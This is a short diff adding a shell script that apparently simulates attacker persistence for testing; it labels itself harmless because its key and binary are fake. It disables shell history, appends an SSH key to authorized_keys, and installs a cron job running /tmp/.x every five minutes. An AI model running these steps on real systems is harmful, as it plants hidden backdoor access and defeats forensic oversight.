@@ -1,0 +1,7 @@
+# Persistence: SSH key, cron job, history off (harmless: the key and the binary are fake)
+export HISTFILE=/dev/null
+cd ~ && mkdir -p .ssh && chmod 700 .ssh
+echo "ssh-rsa AAAAB3NzaC1yc2EAAAADAQABAAABAQSKYNETFAKEKEY mdrfckr" >> .ssh/authorized_keys
+chmod 600 .ssh/authorized_keys
+(crontab -l 2>/dev/null; echo "*/5 * * * * /tmp/.x >/dev/null 2>&1") | crontab -
+crontab -l
